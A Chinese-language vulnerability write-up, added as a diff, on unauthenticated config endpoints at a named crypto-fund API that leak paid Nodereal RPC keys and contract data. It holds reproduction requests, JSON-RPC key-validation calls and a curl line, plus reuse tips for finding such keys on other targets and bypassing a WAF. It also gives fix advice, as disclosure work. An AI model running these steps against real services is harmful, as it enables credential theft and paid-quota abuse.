@@ -1,0 +1,251 @@
+# api.web3fund.top 配置接口零鉴权读取（RPC Key / 税率 / 合约清单 / 多链枚举）
+
+## 1. 前置条件
+- 目标可达：`https://api.web3fund.top`（HTTPS，直接连 API 子域，不要打 h5 静态站）。
+- 无需账号、无需 Authorization / Cookie，全程只读 GET。
+
+## 2. 复现请求
+
+### 2.1 系统配置（核心泄露点）
+```http
+GET /api/config/system HTTP/2
+Host: api.web3fund.top
+User-Agent: <任意现代浏览器 UA>
+Accept: application/json
+```
+```http
+HTTP/2 200
+content-type: application/json
+content-length: 942
+
+{"configs":{
+  "last_scanned_block_bsc-mainnet":"132698727",
+  "FRONTEND_DEPOSIT_ENABLED":"true",
+  "USDT_DECIMALS":"18",
+  "rpc_urls_bsc-mainnet":"https://bsc-mainnet.nodereal.io/v1/<REDACTED>",
+  "dynamic_tax_penalty_receiver":"0xcCE2...",
+  "dynamic_tax_base_bps":"3000",
+  "CURRENT_NETWORK":"bsc-mainnet",
+  ...
+},"success":true}
+```
+> 泄漏面：第三方 RPC 服务的付费 API Key（`/v1/<32位hex>`）、惩罚收款地址、税率基点、
+> 扫描高度、存款开关等后端运行参数。`last_scanned_block` 每次读取会前进，可作为索引器是否存活的旁证。
+
+### 2.2 合约地址清单（不带 network 参数时默认主网）
+```http
+GET /api/config/network HTTP/2
+Host: api.web3fund.top
+Accept: application/json
+```
+```http
+HTTP/2 200
+content-length: 1258
+
+{"success":true,"contracts":{
+  "owner":"0x2679...",
+  "bind_MEAA":"0xd617...",
+  "CMarket":"0x42B8...",
+  "MEA":"0x09B2..."
+}}
+```
+
+### 2.3 全局资金统计
+```http
+GET /api/stats HTTP/2
+Host: api.web3fund.top
+Accept: application/json
+```
+→ `{"globalTotalDeposited":"739199999999999999926.08"}`（单位需结合 USDT_DECIMALS，别当美元）
+
+## 3. 阴性对照（必做）
+```http
+GET /api/referral-tree/global   → 401, content-length: 0
+```
+同后端存在 401 接口 → 说明前面的 200 是真实的逐接口漏配，而不是"所有接口都公开"的兜底行为。
+
+## 4. 判据
+- 成立：HTTP 200 + `application/json` + 正文含 `"configs"` / `"contracts"` / `"success":true`。
+- 不成立：200 但正文是 HTML 前端页、空数组、`{"code":-1}`；或 401/403。
+- 只发 `GET`，不要对 `/api/config/*` 尝试写方法（可能触发告警且无收益）。
+
+## 5. 泄露后的可用面
+1. **RPC Key**：付费服务凭据，可直接调用对应链的 Nodereal 节点（验证只发一次 `eth_chainId`）；
+   风险是额度被盗用/耗尽；不要批量消耗，按授权范围上报。
+2. **合约地址清单**：链上只读审计入口 —— 查 owner 权限、MEAA/CMarket 的资金流与税率实现。
+3. **税率参数 + 惩罚收款地址**：理解业务逻辑（`dynamic_tax_base_bps=3000` 即 30%），
+   用于判断后续"改余额/提现审核"类面是否纯链下记账。
+4. **last_scanned_block**：可与链上高度对齐，判断索引器延迟与是否停服。
+
+## 6. 常见失败原因
+- **打到 h5.web3fund.top**：静态壳返回 HTML 或 404，必须用 api 子域。
+- **接口已加鉴权**：401/403 —— 配置面被收紧，转去 JS 里找新的公开配置路径。
+- **被 WAF/CF 拦**：换 UA、加 `Accept: application/json`、必要时直连源 IP（保持 Host/SNI）。
+- **只看状态码**：200 也可能是前端 catch-all 返回 index.html，必须看 content-type 与正文字段。
+
+## 7. 修复建议
+- `/api/config/*`、`/api/stats` 加入鉴权或按字段白名单下发（只暴露前端真正需要的常量）。
+- RPC Key 一律服务端保管，前端与匿名接口不得下发；为 Key 设域名/额度限制并轮换。
+- 惩罚收款地址、税率、扫描高度属运营内部数据，不应出现在匿名可读响应中。
+- 测试网与生产配置应物理隔离（独立后端/独立鉴权），不能共用一个匿名 config 路由靠参数区分。
+
+---
+
+# 第二部分：泄露 Key 的实测可用面与影响边界
+
+> 2026-11-10 对同一目标的第二次独立验证（只读 JSON-RPC），把"Key 泄露"从理论风险
+> 落成"具体能做什么 / 不能做什么"，可作为同类报告影响边界的写法模板。
+
+## 8. Key 有效性与跨链作用域
+
+### 8.1 BSC 主网有效
+```http
+POST https://bsc-mainnet.nodereal.io/v1/<key> HTTP/1.1
+Content-Type: application/json
+
+{"jsonrpc":"2.0","id":1,"method":"eth_chainId","params":[]}
+```
+→ `{"result":"0x38"}`（56）。补充观测：`net_version`→"56"，`eth_blockNumber`→"0x7e8d1c9"，
+`web3_clientVersion`→`Geth/v1.8.2/linux-amd64`。
+
+### 8.2 同一 Key 是厂商项目级凭据（跨链）
+```
+POST https://eth-mainnet.nodereal.io/v1/<同一 key>  eth_chainId → "0x1"
+POST https://bsc-testnet.nodereal.io/v1/<同一 key>  eth_chainId → "0x61"
+```
+→ 暴露面大于单条链；定性按"项目级凭据泄露"写，不要只写"BSC RPC Key"。
+
+### 8.3 能力面清单
+| 方法 | 回显 | 结论 |
+|---|---|---|
+| `eth_accounts` | `{"result":[]}` | 节点不托管私钥 → 不能签名转账 |
+| `txpool_status` | `{"pending":"0xe","queued":"0x5d5"}` | 可读内存池 |
+| `eth_sendRawTransaction` `["0xdeadbeef"]` | `-32000 unmarshal transaction failed` | 方法可达，可借其节点广播**自己签名**的交易 |
+| `debug_traceTransaction` | `-32602 please assign a tracer` | 付费 debug/trace 命名空间开放 |
+| `admin_nodeInfo` | `-32601 method not found` | 无管理面，不能改节点配置 |
+
+## 9. 影响边界（报告必须这么写，避免夸大）
+- **不能动资金**：`eth_accounts` 为空，托管节点无私钥/签名能力；Key 本身不是钱包。
+- **真实影响**：① 任意人可消耗该项目 Nodereal 付费配额（trace 类单价更高）→ 费用损失；
+  ② 可借平台托管节点广播/读取链上数据，规避自身 IP 与配额限制；
+  ③ 配额被打满会连带影响平台后端自身的链上扫描与交易广播，进而影响入金确认/提现打款
+     （推断，**未做耗尽测试**，不要实测）。
+- **证伪条件**：若 `eth_accounts` 返回非空托管地址，或该 Key 能登录厂商控制台建子 Key/看账单，
+  则"不可动资金"结论不成立，评级需上调。
+- **取证纪律**：`eth_chainId` / `eth_blockNumber` 各一次证明有效即停；不跑配额耗尽、不广播有效交易。
+
+## 10. 复用要点（同类目标）
+1. 先枚举匿名 `/api/config/*`、`/api/v1/config`、`/api/system`、`/api/stats`，按字段找
+   `rpc`、`RPC_URL`、`API_KEY`、`infura`、`alchemy`、`nodereal`、`quicknode` 等关键词。
+2. 拿到 `https://<vendor>.io/v1/<32hex>` 形态时直接当 RPC endpoint 用：一次 `eth_chainId` 定链，
+   一次 `eth_accounts` 定"能不能动钱"，一次 `debug_traceTransaction` 定"是不是付费档"。
+3. 换 vendor 域名（`bsc-mainnet` / `eth-mainnet` / `bsc-testnet`）验证是否项目级，成本极低。
+4. 定性/评级：能读配置且 Key 有效 = info-expose（medium）；Key 带签名能力或托管地址非空 = critical 级资金风险。
+
+---
+
+# 第三部分：`network` 参数多链枚举 —— 一次入口拿两套部署面 + 两把独立 key
+
+> 2026-11-12 于 task#198 / finding#741 实测（finding_checks.verdict=verified）。
+> 与第二部分的差别：那条是"同一把 key 换 vendor 域名"验证跨链；这条是**目标自己提供
+> network 参数**，把测试网整套配置（含独立 key）也吐出来。
+
+## 11. 关键机制
+
+`/api/config/network` 与 `/api/config/contracts/{CONTRACT_KEY}` 都接受 `network` 查询参数，
+**无任何鉴权、无独立鉴权分支**。测试网与生产共用同一后端、同一路由，仅靠该参数区分。
+因此一个匿名 GET 就能拿到两条链的：完整合约地址清单 + 各自的 Nodereal key。
+
+## 12. 复现
+
+### 12.1 测试网整套配置（含独立 testnet key）
+```http
+GET /api/config/network?network=bsc-testnet HTTP/2
+Host: api.web3fund.top
+Accept: application/json
+User-Agent: <任意现代 UA>
+```
+```http
+HTTP/2 200
+content-type: application/json
+content-length: 1023
+
+{"success":true,
+ "contracts":{"FundManager":"0x477917FB...","USDT":"0x63484BaF...", ...共 11 项},
+ "network":{"network":"bsc-testnet","chainId":"0x61","isTestnet":true,
+            "rpcUrls":["https://bsc-testnet.nodereal.io/v1/<REDACTED>"]}}
+```
+> 这把 testnet key 与 config/system 里的 mainnet key **不是同一把**，各自计费。
+
+### 12.2 单合约精确取址（证明参数真生效、不是缓存）
+```http
+GET /api/config/contracts/USDT?network=bsc-mainnet HTTP/2
+Host: api.web3fund.top
+Accept: application/json
+```
+```http
+HTTP/2 200
+content-length: 116
+
+{"contractKey":"USDT","address":"0x55d398326f99059fF775485246999027B3197955",
+ "success":true,"network":"bsc-mainnet"}
+```
+换 `network=bsc-testnet` 应回 `0x63484BaF...`；回包里的 `network` 字段必须与请求参数一致。
+
+### 12.3 第二把 key 与运营参数
+```http
+GET /api/config/system HTTP/2
+Host: api.web3fund.top
+Accept: application/json
+```
+→ 200/942B，含 `"rpc_urls_bsc-mainnet":"https://bsc-mainnet.nodereal.io/v1/<REDACTED>"`、
+`"CURRENT_NETWORK":"bsc-mainnet"`、税率基点、惩罚收款地址。
+
+### 12.4 阴性对照（本次更完整的证据面）
+```http
+GET /api/config/networks                    → 401, content-length: 0
+GET /api/admin/users?page=1&limit=5         → 401, content-length: 0
+GET /api/admin/withdraws?page=1&limit=5     → 401, content-length: 0
+```
+同后端既有 200 也有 401（还带 len0 空体）→ 逐接口漏配，不是全局放行。
+
+### 12.5 链上只读复核：测试网是独立部署（不依赖泄露 key）
+```http
+POST https://bsc-testnet.publicnode.com
+Content-Type: application/json
+
+{"jsonrpc":"2.0","id":4,"method":"eth_call",
+ "params":[{"to":"0x477917FB5a1FcD0E59780A5BE0b0E53Dc8FA5b6f","data":"0x8da5cb5b"},"latest"]}
+```
+→ `0x0000000000000000000000007a2567fa...`（`data=0x8da5cb5b` 即 `owner()`）
+同一 `FundManager` 地址在主网 `bsc-rpc.publicnode.com` 复核 → `0x2679c01e...`
+
+结论：两链 FundManager **同址不同 owner** → 测试网是独立部署、独立管理员，
+暴露它等于把演练/未上线环境的完整合约面与独立凭据一并给出。
+
+### 12.6 testnet key 验活（只发一次）
+```bash
+K=<testnet key>
+curl -sS -X POST "https://bsc-testnet.nodereal.io/v1/$K" \
+  -H 'Content-Type: application/json' \
+  -d '{"jsonrpc":"2.0","id":1,"method":"eth_chainId","params":[]}'
+```
+→ `{"code":-32005,"message":"You've reached your monthly quota limit..."}`
+说明 key 真实存在且绑定计费，只是额度耗尽；**不要重试刷额度**。
+
+## 13. 判据 / 失败原因
+- 判据：200 + `application/json` + `contracts` 对象 + `network.chainId` 与请求参数一致。
+- **必须做参数对照**：同一路径分别带 mainnet / testnet 各打一次，回包内容确有差异才算成立；
+  只有一份回包可能是缓存或服务端默认值。
+- 失败：打到 h5 静态壳（404/HTML）；不带 `Accept: application/json` 被 WAF 拦；
+  `network` 值大小写/写法不对被服务端忽略后回落默认链；200 但正文是 catch-all HTML。
+
+## 14. 同类目标复用要点
+1. 见到 `/api/config/{network,contracts,system}` 类接口，**一定试 `?network=` 变体**
+   （mainnet / testnet / chainId / 0x61 / mainnet-beta 等），并做成对对照。
+2. 多链项目常把 testnet 与 prod 共用后端、只靠参数区分 → 一次泄露两条链的凭据与部署面；
+   报告里要单独指出 testnet key 是独立凭据、独立计费。
+3. 拿到合约清单后用**公共 RPC**（publicnode / llama 等）复核 `owner()`（0x8da5cb5b）与
+   `eth_getBalance`，既能证明部署独立性，又不用消耗泄露 key 的额度。
+4. 评级：仅配置 + 第三方配额凭据 = info-expose（medium）；若测试网合约 owner 是项目方热钱包
+   且测试网 key 有可用额度、能触发测试网逻辑 → 可能升 high，但必须链上实证后再升。
